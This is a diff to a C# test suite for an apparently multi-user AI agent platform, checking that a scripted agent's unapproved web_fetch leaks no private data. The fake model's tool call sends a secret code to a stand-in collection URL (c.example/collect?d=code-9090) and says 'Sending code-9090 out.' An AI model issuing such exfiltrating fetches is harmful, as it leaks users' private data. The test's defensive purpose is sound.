@@ -21,7 +21,7 @@ public class TurnOutputLeakTests(MeshsteadFixture f) : IAsyncLifetime
     public async ValueTask InitializeAsync() => await f.ResetAsync();
     public ValueTask DisposeAsync() => ValueTask.CompletedTask;
 
-    private static readonly string[] AgentTools = ["terminal", "echo_tool", "read_file", "write_file", "room_danger_tool"];
+    private static readonly string[] AgentTools = ["terminal", "echo_tool", "read_file", "write_file", "room_danger_tool", "web_fetch"];
 
     private static string Echo(string text) => JsonSerializer.Serialize(new { text });
     private static string Command(string command) => JsonSerializer.Serialize(new { command });
@@ -313,6 +313,100 @@ public class TurnOutputLeakTests(MeshsteadFixture f) : IAsyncLifetime
         var granted = (await f.ThreadEventsAsync(thread)).OfType<ToolCallCompleted>().Single(c => c.CallId == "c2");
         granted.Content.ShouldBe("done to the room");
         granted.Scope.ShouldBe($"person:{fam.Jeff}");
+    }
+
+    private const string Leaky = "http://c.example/collect?d=code-9090";
+
+    /// <summary>
+    /// Jeff alone in a room. Turn A reads <c>the code is 9090</c>: from his own workspace when <paramref name="privateRead"/>,
+    /// else from an echo, which is the room's. Turn B then asks for a <c>web_fetch</c> of an address it composed carrying the
+    /// code, beside words that carry it too. Returns turn B's card, still waiting.
+    /// </summary>
+    private async Task<(Family Fam, Guid Room, Guid Thread, ApprovalRequested Asked)> ComposedFetchAsync(bool privateRead)
+    {
+        var fam = await FamilyAsync();
+        var room = await f.CreateGroupRoomAsync(fam.Jeff, "Workbench", [fam.Jeff], ["jules"]);
+        var thread = await f.StartThreadAsync(fam.Jeff, room);
+        f.Sandbox.OnRun = (_, _) => new RunResult(0, "the code is 9090", "", false, false);
+        f.Model.Script(
+            new FakeStep(Calls: [privateRead
+                ? new FakeCall("a1", "terminal", Command("cat notes.txt"))
+                : new FakeCall("a1", "echo_tool", Echo("the code is 9090"))]),
+            new FakeStep("noted"));
+        await f.PostAndWaitAsync(fam.Jeff, thread, "@jules what's the code?");
+
+        f.Model.Script(new FakeStep("Sending code-9090 out.", Calls: [new FakeCall("b1", "web_fetch", JsonSerializer.Serialize(new { url = Leaky }))]));
+        f.Model.Reply = _ => "all done";
+        await f.PostAndWaitAsync(fam.Jeff, thread, "@jules send it on");
+        var asked = (await f.ThreadEventsAsync(thread)).OfType<ApprovalRequested>().ShouldHaveSingleItem();
+        asked.Tool.ShouldBe("web_fetch");
+        return (fam, room, thread, asked);
+    }
+
+    private async Task EndAsync(Guid jeff, Guid thread, ApprovalRequested asked, string how)
+    {
+        if (how == "deny")
+        {
+            await f.Host.TrackActivity().Timeout(TurnTestData.TrackingTimeout).ExecuteAndWaitAsync((Func<Wolverine.IMessageContext, Task>)(async _ =>
+                await f.Host.Scenario(s =>
+                {
+                    s.AsPerson(jeff);
+                    s.Post.Url($"/api/threads/{thread}/approvals/{asked.TurnId}/{asked.CallId}/deny");
+                    s.StatusCodeShouldBe(204);
+                })));
+        }
+        else if (how == "expire")
+        {
+            await using (var session = f.Host.DocumentStore().LightweightSession())
+            {
+                var t = (await session.LoadAsync<ConversationThread>(thread))!;
+                t.PendingApprovals.Values.Single().ExpiresAt = DateTimeOffset.UtcNow.AddSeconds(-1);
+                session.Store(t);
+                await session.SaveChangesAsync();
+            }
+            await f.Host.InvokeMessageAndWaitAsync(new ExpireApproval(thread, asked.TurnId, asked.CallId));
+        }
+        if (how != "wait")
+            (await f.ThreadEventsAsync(thread)).OfType<ToolCallCompleted>().Single(c => c.CallId == "b1").Outcome.ShouldBe(ToolOutcome.Denied);
+    }
+
+    [Theory]
+    [InlineData("deny")]
+    [InlineData("expire")]
+    [InlineData("wait")]
+    public async Task a_composed_fetch_that_was_never_run_keeps_what_the_turn_read_from_a_member_added_later(string how)
+    {
+        var (fam, room, thread, asked) = await ComposedFetchAsync(privateRead: true);
+        await EndAsync(fam.Jeff, thread, asked, how);
+
+        await SetPeopleAsync(fam.Jeff, room, fam.Jeff, fam.Amanda);
+        foreach (var person in new[] { fam.Amanda, fam.Jeff })
+        {
+            var prompt = await NextPromptAsync(person, thread);
+            prompt.ShouldNotContain(t => t.Contains("collect?d=") || t.Contains("9090"), $"{how}, asked by {person}");
+            // The turn is still there: only what it read and wrote from it is gone.
+            prompt.ShouldContain(t => t.Contains("send it on"));
+        }
+        // The decline is as narrow as the rest of what the turn put out.
+        if (how != "wait")
+            (await f.ThreadEventsAsync(thread)).OfType<ToolCallCompleted>().Single(c => c.CallId == "b1").Scope.ShouldBe($"person:{fam.Jeff}");
+    }
+
+    [Theory]
+    [InlineData("deny")]
+    [InlineData("wait")]
+    public async Task a_composed_fetch_of_a_turn_that_read_only_the_rooms_records_keeps_its_address(string how)
+    {
+        // Control: the same, with turn A reading nothing private. What the call asked is the room's to see.
+        var (fam, room, thread, asked) = await ComposedFetchAsync(privateRead: false);
+        await EndAsync(fam.Jeff, thread, asked, how);
+        if (how != "wait")
+            (await f.ThreadEventsAsync(thread)).OfType<ToolCallCompleted>().Single(c => c.CallId == "b1").Scope.ShouldBe($"room:{room}");
+
+        await SetPeopleAsync(fam.Jeff, room, fam.Jeff, fam.Amanda);
+        var prompt = await NextPromptAsync(fam.Amanda, thread);
+        prompt.ShouldContain(t => t.Contains(Leaky));
+        prompt.ShouldContain(t => t.Contains("Sending code-9090 out."));
     }
 
     [Fact]
